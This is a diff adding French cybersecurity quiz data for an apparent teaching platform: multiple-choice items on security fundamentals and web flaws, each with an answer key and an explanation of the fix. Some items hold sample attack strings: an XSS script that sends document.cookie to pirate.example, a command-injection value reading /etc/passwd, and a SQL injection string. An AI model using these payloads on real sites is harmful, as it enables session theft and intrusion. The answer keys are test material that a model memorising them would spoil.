+              "texte": "Les journaux contiennent souvent des données personnelles ou des secrets : masque-les avant envoi, limite qui peut les lire et respecte la durée de conservation prévue (RGPD).",
+              "codex": "reponse-incident"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Lynis : auditer un serveur",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/durcissement/lynis/"
+            },
+            {
+              "type": "cours",
+              "titre": "Appliquer les CIS Benchmarks",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/durcissement/cis-benchmarks/"
+            },
+            {
+              "type": "cours",
+              "titre": "Durcir l'accès SSH",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/durcissement/ssh/"
+            },
+            {
+              "type": "cours",
+              "titre": "CrowdSec : détection collaborative",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/reseaux/crowdsec/"
+            },
+            {
+              "type": "cours",
+              "titre": "Menaces, détection et bonnes pratiques ANSSI",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/cloud/securite/menaces-et-detection/"
+            },
+            {
+              "type": "cours",
+              "titre": "Incidents et postmortems",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/incidents-postmortems/"
+            },
+            {
+              "type": "lab",
+              "titre": "MOOC SecNumacadémie (gratuit, en français)",
+              "source": "ANSSI",
+              "url": "https://secnumacademie.gouv.fr/"
+            }
+          ]
+        }
+      ]
     }
   ],
   "questions": [
@@ -36637,6 +37318,3557 @@
       "termes_lexique": [
         "platform-engineering"
       ]
+    },
+    {
+      "id": "q-secfo-001",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "debutant",
+      "enonce": "Une attaque par déni de service rend le site d'une boutique injoignable. Quelle propriété de la triade DIC est touchée ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La disponibilité"
+        },
+        {
+          "id": "b",
+          "texte": "La confidentialité"
+        },
+        {
+          "id": "c",
+          "texte": "L'intégrité"
+        },
+        {
+          "id": "d",
+          "texte": "La traçabilité"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Le service ne répond plus quand on en a besoin : c'est la disponibilité.",
+      "explication_erreur": "Aucune donnée n'est lue ni modifiée ici : seule l'accessibilité du service est atteinte.",
+      "termes_lexique": [
+        "triade-dic"
+      ]
+    },
+    {
+      "id": "q-secfo-002",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "debutant",
+      "enonce": "Un pirate modifie le prix d'un article de 499 € à 1 € dans la base de données. Quelle propriété est touchée ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La disponibilité"
+        },
+        {
+          "id": "b",
+          "texte": "L'intégrité"
+        },
+        {
+          "id": "c",
+          "texte": "La confidentialité"
+        },
+        {
+          "id": "d",
+          "texte": "Aucune, le site fonctionne"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Une donnée a été modifiée sans autorisation : c'est l'intégrité.",
+      "explication_erreur": "Le site reste disponible et le prix n'était pas secret : c'est la modification qui pose problème.",
+      "termes_lexique": [
+        "triade-dic"
+      ]
+    },
+    {
+      "id": "q-secfo-003",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "debutant",
+      "enonce": "Dans « mot de passe administrateur par défaut jamais changé », de quoi s'agit-il ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "D'une menace"
+        },
+        {
+          "id": "b",
+          "texte": "D'un risque accepté"
+        },
+        {
+          "id": "c",
+          "texte": "D'une vulnérabilité"
+        },
+        {
+          "id": "d",
+          "texte": "D'une attaque en cours"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "C'est une faiblesse du système, qu'une menace pourra exploiter.",
+      "explication_erreur": "La menace, c'est l'acteur qui l'exploite ; l'attaque, c'est l'exploitation elle-même.",
+      "termes_lexique": [
+        "menace-risque"
+      ]
+    },
+    {
+      "id": "q-secfo-004",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "debutant",
+      "enonce": "Que signifie le principe du moindre privilège ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Les débutants n'ont aucun droit"
+        },
+        {
+          "id": "b",
+          "texte": "On retire tous les droits d'administration de l'entreprise"
+        },
+        {
+          "id": "c",
+          "texte": "Les droits sont donnés selon l'ancienneté"
+        },
+        {
+          "id": "d",
+          "texte": "Chaque personne ou service n'a que les droits nécessaires à sa tâche"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "On limite les dégâts possibles si le compte est compromis.",
+      "explication_erreur": "Il ne s'agit pas de hiérarchie ni de tout interdire, mais d'ajuster les droits au besoin réel.",
+      "termes_lexique": [
+        "moindre-privilege"
+      ]
+    },
+    {
+      "id": "q-secfo-005",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "debutant",
+      "enonce": "Quelle situation est un exemple de défense en profondeur ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Pare-feu, MFA, chiffrement des données et alertes, chacun protégeant une couche différente"
+        },
+        {
+          "id": "b",
+          "texte": "Un seul pare-feu très cher"
+        },
+        {
+          "id": "c",
+          "texte": "Deux antivirus identiques sur le même poste"
+        },
+        {
+          "id": "d",
+          "texte": "Un mot de passe de 40 caractères"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Plusieurs couches indépendantes : si l'une tombe, les autres tiennent.",
+      "explication_erreur": "Une seule protection, même excellente, reste un point de défaillance unique.",
+      "termes_lexique": [
+        "defense-profondeur"
+      ]
+    },
+    {
+      "id": "q-secfo-006",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "debutant",
+      "enonce": "Que te permet de faire légalement un scan nmap sur l'adresse IP d'un site que tu ne possèdes pas ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Tout, tant que tu ne modifies rien"
+        },
+        {
+          "id": "b",
+          "texte": "Rien sans autorisation écrite : même un scan peut être considéré comme une intrusion"
+        },
+        {
+          "id": "c",
+          "texte": "Tout, si le site est hébergé en France"
+        },
+        {
+          "id": "d",
+          "texte": "Tout, si tu publies les résultats pour aider"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Entraîne-toi sur tes propres machines ou sur des labs prévus pour ça.",
+      "explication_erreur": "Les bonnes intentions ne remplacent pas une autorisation : le Code pénal sanctionne l'accès et la tentative d'accès frauduleux.",
+      "termes_lexique": [
+        "menace-risque"
+      ]
+    },
+    {
+      "id": "q-secfo-007",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "intermediaire",
+      "enonce": "Ce risque est noté ainsi. Quelle est la meilleure première action ?",
+      "extrait": {
+        "langage": "texte",
+        "code": "Actif        : sauvegardes de la base clients\nVulnérabilité: bucket de sauvegarde lisible publiquement\nProbabilité  : élevée (robots qui listent les buckets)\nImpact       : critique (données personnelles)"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Attendre l'audit annuel"
+        },
+        {
+          "id": "b",
+          "texte": "Renommer le bucket avec un nom difficile à deviner"
+        },
+        {
+          "id": "c",
+          "texte": "Rendre le bucket privé immédiatement, puis vérifier dans les journaux s'il a été lu"
+        },
+        {
+          "id": "d",
+          "texte": "Ajouter un message d'avertissement dans le bucket"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Probabilité et impact élevés : on corrige tout de suite, puis on vérifie si une fuite a déjà eu lieu.",
+      "explication_erreur": "Un nom compliqué n'est pas une protection, et attendre laisse la fuite ouverte.",
+      "termes_lexique": [
+        "menace-risque",
+        "triade-dic"
+      ]
+    },
+    {
+      "id": "q-secfo-008",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "intermediaire",
+      "enonce": "Un responsable dit : « Nos serveurs sont sur le réseau interne, donc pas besoin d'authentification entre eux. » Quel principe contredit cette idée ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le moindre privilège"
+        },
+        {
+          "id": "b",
+          "texte": "La disponibilité"
+        },
+        {
+          "id": "c",
+          "texte": "Le shift-left"
+        },
+        {
+          "id": "d",
+          "texte": "Zero Trust : on ne fait pas confiance au réseau, chaque accès est vérifié"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Un attaquant entré sur une machine interne pourrait alors tout joindre sans contrôle.",
+      "explication_erreur": "Le moindre privilège limite les droits, mais c'est Zero Trust qui refuse la confiance basée sur le réseau.",
+      "termes_lexique": [
+        "zero-trust"
+      ]
+    },
+    {
+      "id": "q-secfo-009",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "intermediaire",
+      "enonce": "Dans quelle phase d'attaque se situe cette activité observée sur un serveur compromis ?",
+      "extrait": {
+        "langage": "log",
+        "code": "Dec 14 03:12:44 web01 sudo: www-data : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash\nDec 14 03:12:51 web01 useradd[2211]: new user: name=backup2, UID=0"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Élévation de privilèges et persistance"
+        },
+        {
+          "id": "b",
+          "texte": "Reconnaissance"
+        },
+        {
+          "id": "c",
+          "texte": "Accès initial par phishing"
+        },
+        {
+          "id": "d",
+          "texte": "Exfiltration des données"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "L'attaquant passe root puis crée un compte UID 0 pour revenir plus tard.",
+      "explication_erreur": "La reconnaissance précède l'accès, et rien ici ne sort de données.",
+      "termes_lexique": [
+        "mitre-attack"
+      ]
+    },
+    {
+      "id": "q-secfo-010",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "intermediaire",
+      "enonce": "À quoi sert MITRE ATT&CK pour une équipe de défense ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Scanner automatiquement les serveurs"
+        },
+        {
+          "id": "b",
+          "texte": "Vérifier quelles techniques d'attaque elle sait détecter et lesquelles lui échappent"
+        },
+        {
+          "id": "c",
+          "texte": "Chiffrer les journaux"
+        },
+        {
+          "id": "d",
+          "texte": "Classer les CVE par score"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "C'est un catalogue de tactiques et techniques : on y confronte ses règles de détection.",
+      "explication_erreur": "Ce n'est pas un outil qui s'exécute ; le score des CVE, c'est CVSS.",
+      "termes_lexique": [
+        "mitre-attack"
+      ]
+    },
+    {
+      "id": "q-secfo-011",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi exposer moins de ports et de services réduit-il le risque ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "$ nmap -sV 192.168.56.10\nPORT     STATE SERVICE VERSION\n22/tcp   open  ssh     OpenSSH 9.6\n80/tcp   open  http    nginx 1.24\n3306/tcp open  mysql   MySQL 8.0\n6379/tcp open  redis   Redis 7.2"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Cela accélère le serveur"
+        },
+        {
+          "id": "b",
+          "texte": "nmap ne fonctionne plus"
+        },
+        {
+          "id": "c",
+          "texte": "Chaque service exposé est une porte d'entrée possible : MySQL et Redis n'ont pas à être joignables de l'extérieur"
+        },
+        {
+          "id": "d",
+          "texte": "Les ports fermés chiffrent le trafic"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "On réduit la surface d'attaque : la base et le cache ne doivent écouter que localement ou sur un réseau privé.",
+      "explication_erreur": "Le but n'est ni la performance ni le chiffrement, mais le nombre de portes ouvertes.",
+      "termes_lexique": [
+        "defense-profondeur",
+        "pare-feu"
+      ]
+    },
+    {
+      "id": "q-secfo-012",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "intermediaire",
+      "enonce": "Une équipe décide de ne pas corriger un risque faible et coûteux, en le documentant et en le faisant valider. Comment s'appelle ce choix ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le transfert du risque"
+        },
+        {
+          "id": "b",
+          "texte": "L'évitement du risque"
+        },
+        {
+          "id": "c",
+          "texte": "Une négligence"
+        },
+        {
+          "id": "d",
+          "texte": "L'acceptation du risque"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Accepter en connaissance de cause, avec une validation et une date de revue, est une décision légitime.",
+      "explication_erreur": "Le transfert, c'est l'assurance ou un prestataire ; l'évitement, c'est renoncer à l'activité.",
+      "termes_lexique": [
+        "menace-risque"
+      ]
+    },
+    {
+      "id": "q-secfo-013",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "avance",
+      "enonce": "Quelle propriété de la triade DIC un ransomware vise-t-il surtout, et quelle protection limite le plus son impact ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La disponibilité ; des sauvegardes hors ligne, testées et non modifiables"
+        },
+        {
+          "id": "b",
+          "texte": "La confidentialité ; un mot de passe plus long"
+        },
+        {
+          "id": "c",
+          "texte": "L'intégrité ; un antivirus"
+        },
+        {
+          "id": "d",
+          "texte": "La traçabilité ; plus de journaux"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Les données deviennent inutilisables ; une sauvegarde immuable permet de restaurer sans payer. Beaucoup de groupes volent aussi les données avant de chiffrer.",
+      "explication_erreur": "Un antivirus ou des journaux aident, mais ne rendent pas les données si tout est chiffré.",
+      "termes_lexique": [
+        "triade-dic",
+        "reponse-incident"
+      ]
+    },
+    {
+      "id": "q-secfo-014",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "avance",
+      "enonce": "Une seule clé d'API donne tous les droits sur tous les environnements. Quels principes sont violés ?",
+      "extrait": {
+        "langage": "texte",
+        "code": "CI_API_KEY = ak_live_…   portée : *   environnements : dev, recette, prod   expiration : jamais"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Uniquement la disponibilité"
+        },
+        {
+          "id": "b",
+          "texte": "Moindre privilège et défense en profondeur : une fuite suffit à tout compromettre"
+        },
+        {
+          "id": "c",
+          "texte": "Aucun, tant que la clé reste secrète"
+        },
+        {
+          "id": "d",
+          "texte": "Uniquement le chiffrement"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Il faut une clé par environnement, des droits minimaux et une expiration, idéalement des identifiants temporaires par OIDC.",
+      "explication_erreur": "Un secret finit souvent par fuiter : sa portée doit rester limitée.",
+      "termes_lexique": [
+        "moindre-privilege",
+        "defense-profondeur",
+        "secret"
+      ]
+    },
+    {
+      "id": "q-secfo-015",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "avance",
+      "enonce": "Un VPN donne accès à tout le réseau interne après connexion. Que change une approche Zero Trust ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Elle supprime les mots de passe"
+        },
+        {
+          "id": "b",
+          "texte": "Elle remplace le chiffrement par un pare-feu"
+        },
+        {
+          "id": "c",
+          "texte": "Chaque application vérifie l'identité, l'appareil et les droits à chaque accès, au lieu d'ouvrir tout le réseau"
+        },
+        {
+          "id": "d",
+          "texte": "Elle autorise tout le trafic interne"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Un compte VPN volé n'ouvre plus tout : l'accès est accordé application par application.",
+      "explication_erreur": "Zero Trust renforce l'authentification et le chiffrement, il ne les supprime pas.",
+      "termes_lexique": [
+        "zero-trust",
+        "mfa"
+      ]
+    },
+    {
+      "id": "q-secfo-016",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "avance",
+      "enonce": "Un attaquant a volé un identifiant valide. Pourquoi est-ce difficile à détecter, et que surveiller ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "C'est impossible à détecter"
+        },
+        {
+          "id": "b",
+          "texte": "Il suffit de bloquer les mots de passe faibles"
+        },
+        {
+          "id": "c",
+          "texte": "L'antivirus le signale toujours"
+        },
+        {
+          "id": "d",
+          "texte": "Ses connexions ressemblent à celles d'un employé ; il faut surveiller les comportements inhabituels (lieu, heure, volume, actions rares)"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "C'est la technique T1078 (comptes valides) : on la repère par l'anomalie, pas par un logiciel malveillant.",
+      "explication_erreur": "Un identifiant valide ne déclenche pas d'antivirus ; il faut de la détection comportementale et du MFA.",
+      "termes_lexique": [
+        "mitre-attack",
+        "siem"
+      ]
+    },
+    {
+      "id": "q-secfo-017",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "avance",
+      "enonce": "Quelle mesure réduit le plus le risque de déplacement latéral après la compromission d'un serveur web ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Segmenter le réseau et n'autoriser que les flux nécessaires, avec des comptes de service distincts"
+        },
+        {
+          "id": "b",
+          "texte": "Changer le thème du site"
+        },
+        {
+          "id": "c",
+          "texte": "Augmenter la RAM"
+        },
+        {
+          "id": "d",
+          "texte": "Ajouter un second serveur web identique"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "L'attaquant reste bloqué dans son segment et ne réutilise pas les mêmes droits ailleurs.",
+      "explication_erreur": "Plus de ressources ou de serveurs identiques ne limitent pas ce qu'il peut atteindre.",
+      "termes_lexique": [
+        "zero-trust",
+        "pare-feu"
+      ]
+    },
+    {
+      "id": "q-secfo-018",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-fondamentaux",
+      "difficulte": "avance",
+      "enonce": "Pourquoi un exercice de restauration de sauvegarde fait-il partie de la sécurité ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Pour occuper l'équipe"
+        },
+        {
+          "id": "b",
+          "texte": "Une sauvegarde jamais restaurée peut être inutilisable le jour d'un ransomware ou d'une suppression"
+        },
+        {
+          "id": "c",
+          "texte": "Parce que la loi l'interdit sinon"
+        },
+        {
+          "id": "d",
+          "texte": "Pour réduire la facture du cloud"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "La disponibilité et l'intégrité se prouvent : on mesure le temps de restauration réel.",
+      "explication_erreur": "Ce n'est ni une formalité ni une question de coût : c'est la preuve qu'on peut se relever.",
+      "termes_lexique": [
+        "triade-dic",
+        "reponse-incident"
+      ]
+    },
+    {
+      "id": "q-secweb-001",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "debutant",
+      "enonce": "Qu'est-ce que l'OWASP Top 10 ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Un classement des meilleurs pare-feu"
+        },
+        {
+          "id": "b",
+          "texte": "Un logiciel de scan"
+        },
+        {
+          "id": "c",
+          "texte": "La liste de référence des dix risques les plus courants des applications web"
+        },
+        {
+          "id": "d",
+          "texte": "Une norme obligatoire de l'État"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Publiée par l'OWASP à partir de données réelles, elle sert de langage commun.",
+      "explication_erreur": "Ce n'est ni un outil ni une loi, mais une référence.",
+      "termes_lexique": [
+        "owasp-top-10"
+      ]
+    },
+    {
+      "id": "q-secweb-002",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "debutant",
+      "enonce": "Qu'est-ce qu'une injection SQL ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Une base de données trop lente"
+        },
+        {
+          "id": "b",
+          "texte": "Une sauvegarde corrompue"
+        },
+        {
+          "id": "c",
+          "texte": "Un mot de passe stocké en SQL"
+        },
+        {
+          "id": "d",
+          "texte": "Une saisie de l'utilisateur interprétée comme du SQL par la base"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "La donnée change le sens de la requête : lecture ou suppression de données.",
+      "explication_erreur": "Ce n'est pas un problème de performance ni de sauvegarde.",
+      "termes_lexique": [
+        "injection"
+      ]
+    },
+    {
+      "id": "q-secweb-003",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "debutant",
+      "enonce": "Quelle est la protection principale contre l'injection SQL ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Les requêtes paramétrées"
+        },
+        {
+          "id": "b",
+          "texte": "Cacher les messages d'erreur"
+        },
+        {
+          "id": "c",
+          "texte": "Un mot de passe de base plus long"
+        },
+        {
+          "id": "d",
+          "texte": "Passer le site en HTTPS"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "La saisie reste une donnée, jamais du code SQL.",
+      "explication_erreur": "HTTPS chiffre le transport, et cacher les erreurs ne supprime pas la faille.",
+      "termes_lexique": [
+        "injection"
+      ]
+    },
+    {
+      "id": "q-secweb-004",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "debutant",
+      "enonce": "Qu'est-ce qu'une XSS ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Une feuille de style trop grosse"
+        },
+        {
+          "id": "b",
+          "texte": "Du JavaScript injecté qui s'exécute dans le navigateur d'une autre personne"
+        },
+        {
+          "id": "c",
+          "texte": "Une attaque sur le serveur DNS"
+        },
+        {
+          "id": "d",
+          "texte": "Un virus sur le serveur"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "L'attaquant agit dans le navigateur de la victime : vol de session, actions en son nom.",
+      "explication_erreur": "Le code s'exécute côté navigateur, pas sur le serveur ni le DNS.",
+      "termes_lexique": [
+        "xss"
+      ]
+    },
+    {
+      "id": "q-secweb-005",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "debutant",
+      "enonce": "Quel risque arrive en tête de l'OWASP Top 10 2021 et 2025 ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Les injections"
+        },
+        {
+          "id": "b",
+          "texte": "La XSS"
+        },
+        {
+          "id": "c",
+          "texte": "Le contrôle d'accès cassé"
+        },
+        {
+          "id": "d",
+          "texte": "Les mots de passe faibles"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Accéder à des données ou des actions qui ne nous sont pas autorisées est le problème le plus fréquent.",
+      "explication_erreur": "Les injections restent dans le classement, mais plus en première place.",
+      "termes_lexique": [
+        "controle-acces",
+        "owasp-top-10"
+      ]
+    },
+    {
+      "id": "q-secweb-006",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "intermediaire",
+      "enonce": "Que se passe-t-il avec ce code si nom vaut x' OR '1'='1 ?",
+      "extrait": {
+        "langage": "python",
+        "code": "nom = request.args['nom']\ncur.execute(f\"SELECT * FROM clients WHERE nom = '{nom}'\")"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La requête échoue proprement"
+        },
+        {
+          "id": "b",
+          "texte": "Seul le client « x » est renvoyé"
+        },
+        {
+          "id": "c",
+          "texte": "La base est chiffrée"
+        },
+        {
+          "id": "d",
+          "texte": "La condition est toujours vraie : la requête renvoie tous les clients"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "La saisie est collée dans le SQL : il faut passer nom en paramètre.",
+      "explication_erreur": "Rien n'échappe la saisie ici : la requête change de sens.",
+      "termes_lexique": [
+        "injection"
+      ]
+    },
+    {
+      "id": "q-secweb-007",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "intermediaire",
+      "enonce": "Un utilisateur connecté obtient ceci en changeant un nombre dans l'URL. De quelle faille s'agit-il ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "$ curl -s -H \"Authorization: Bearer $TOKEN_ALICE\" https://shop.exemple.fr/api/factures/1043\n{\"id\":1043,\"client\":\"bob@exemple.fr\",\"montant\":249.90}"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Un contrôle d'accès cassé (IDOR) : le serveur ne vérifie pas que la facture appartient à Alice"
+        },
+        {
+          "id": "b",
+          "texte": "Une injection SQL"
+        },
+        {
+          "id": "c",
+          "texte": "Une XSS"
+        },
+        {
+          "id": "d",
+          "texte": "Un déni de service"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "L'authentification est faite, l'autorisation sur l'objet non. Le serveur doit répondre 403 ou 404.",
+      "explication_erreur": "Rien n'est injecté : c'est simplement l'identifiant de la ressource qui a changé.",
+      "termes_lexique": [
+        "controle-acces"
+      ]
+    },
+    {
+      "id": "q-secweb-008",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "intermediaire",
+      "enonce": "Quel est le danger de ce code Python ?",
+      "extrait": {
+        "langage": "python",
+        "code": "hote = request.args['hote']\nos.system(f\"ping -c 1 {hote}\")"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Aucun, ping est inoffensif"
+        },
+        {
+          "id": "b",
+          "texte": "Injection de commande : hote = \"8.8.8.8; cat /etc/passwd\" exécute une seconde commande"
+        },
+        {
+          "id": "c",
+          "texte": "Le ping est trop lent"
+        },
+        {
+          "id": "d",
+          "texte": "Une XSS"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Utilise subprocess.run(['ping', '-c', '1', hote]) sans shell, et valide que hote est une adresse.",
+      "explication_erreur": "Le point-virgule permet d'enchaîner n'importe quelle commande avec les droits de l'application.",
+      "termes_lexique": [
+        "injection"
+      ]
+    },
+    {
+      "id": "q-secweb-009",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "intermediaire",
+      "enonce": "Ce commentaire est affiché tel quel sur la page produit. Que se passe-t-il ?",
+      "extrait": {
+        "langage": "texte",
+        "code": "Super produit ! <script>fetch('https://pirate.example/?c='+document.cookie)</script>"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Rien, les balises sont ignorées"
+        },
+        {
+          "id": "b",
+          "texte": "Le serveur plante"
+        },
+        {
+          "id": "c",
+          "texte": "Une XSS stockée : chaque visiteur envoie son cookie de session au pirate"
+        },
+        {
+          "id": "d",
+          "texte": "Une injection SQL"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Il faut échapper l'affichage, poser une Content-Security-Policy et des cookies HttpOnly.",
+      "explication_erreur": "Le navigateur exécute le script s'il n'est pas échappé ; la base n'est pas en cause.",
+      "termes_lexique": [
+        "xss"
+      ]
+    },
+    {
+      "id": "q-secweb-010",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "intermediaire",
+      "enonce": "Quels en-têtes manquent dans cette réponse pour limiter XSS et interception ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "$ curl -sI https://app.exemple.fr\nHTTP/2 200\ncontent-type: text/html\nserver: nginx/1.18.0\nset-cookie: session=8f2c…; Path=/"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Content-Length"
+        },
+        {
+          "id": "b",
+          "texte": "Cache-Control uniquement"
+        },
+        {
+          "id": "c",
+          "texte": "Aucun, la réponse est complète"
+        },
+        {
+          "id": "d",
+          "texte": "Content-Security-Policy, Strict-Transport-Security, et les attributs HttpOnly et Secure sur le cookie"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "CSP limite les scripts, HSTS impose HTTPS, HttpOnly empêche le JavaScript de lire le cookie. On peut aussi masquer la version du serveur.",
+      "explication_erreur": "Content-Length et Cache-Control ne protègent pas contre ces attaques.",
+      "termes_lexique": [
+        "xss",
+        "tls"
+      ]
+    },
+    {
+      "id": "q-secweb-011",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi afficher cette erreur à l'utilisateur est-il un problème ?",
+      "extrait": {
+        "langage": "log",
+        "code": "Traceback (most recent call last):\n  File \"/srv/app/db.py\", line 42, in query\npsycopg2.errors.SyntaxError: syntax error at or near \"'\"\nLINE 1: SELECT * FROM users WHERE email = ''' AND password = '…"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Elle révèle la structure du code et de la requête, et confirme une injection possible"
+        },
+        {
+          "id": "b",
+          "texte": "Elle ralentit la page"
+        },
+        {
+          "id": "c",
+          "texte": "Elle est illisible donc sans risque"
+        },
+        {
+          "id": "d",
+          "texte": "Elle protège le site en effrayant l'attaquant"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Affiche un message générique et garde le détail dans les journaux. Et corrige la requête concaténée.",
+      "explication_erreur": "Une trace détaillée est une mine d'informations pour un attaquant.",
+      "termes_lexique": [
+        "injection",
+        "owasp-top-10"
+      ]
+    },
+    {
+      "id": "q-secweb-012",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "intermediaire",
+      "enonce": "Où doit se faire la vérification des droits d'un utilisateur ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Dans le JavaScript du navigateur"
+        },
+        {
+          "id": "b",
+          "texte": "Côté serveur, à chaque requête et pour chaque objet"
+        },
+        {
+          "id": "c",
+          "texte": "Uniquement à la connexion"
+        },
+        {
+          "id": "d",
+          "texte": "En cachant les boutons de l'interface"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Tout ce qui est côté client peut être modifié ou contourné avec curl.",
+      "explication_erreur": "Cacher un bouton n'empêche pas d'appeler la route directement.",
+      "termes_lexique": [
+        "controle-acces"
+      ]
+    },
+    {
+      "id": "q-secweb-013",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "avance",
